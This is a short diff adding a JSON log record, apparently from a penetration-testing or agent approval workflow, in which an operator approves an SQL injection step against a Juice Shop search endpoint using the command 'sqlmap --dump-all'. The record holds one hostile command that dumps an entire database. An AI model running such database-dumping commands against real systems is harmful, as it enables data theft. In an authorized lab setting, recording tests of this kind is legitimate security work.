@@ -1,0 +1,9 @@
+{
+  "technique": "approval_decision",
+  "target": "http://juice-shop:3000/rest/products/search?q=test",
+  "command": [
+    "SQL Injection",
+    "sqlmap --dump-all"
+  ],
+  "result": "approved by operator (req_id=19de9cd1, parameter=None)"
+}
